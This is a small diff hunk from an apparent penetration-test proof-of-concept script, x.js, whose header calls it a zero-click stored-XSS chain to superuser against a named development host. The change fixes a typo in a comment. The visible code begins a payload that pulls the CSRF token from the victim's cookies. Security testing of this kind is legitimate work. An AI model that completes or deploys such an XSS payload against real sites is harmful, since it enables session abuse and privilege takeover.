@@ -1,5 +1,5 @@
 // x.js — Zero-click stored-XSS → superuser chain
-// Target: dev.coegi.tech | Authorized pentest PoC (F-2026-24252)h
+// Target: dev.coegi.tech | Authorized pentest PoC (F-2026-24252)
 
 (async () => {
   const csrf = document.cookie.split('csrftoken=')[1].split(';')[0];
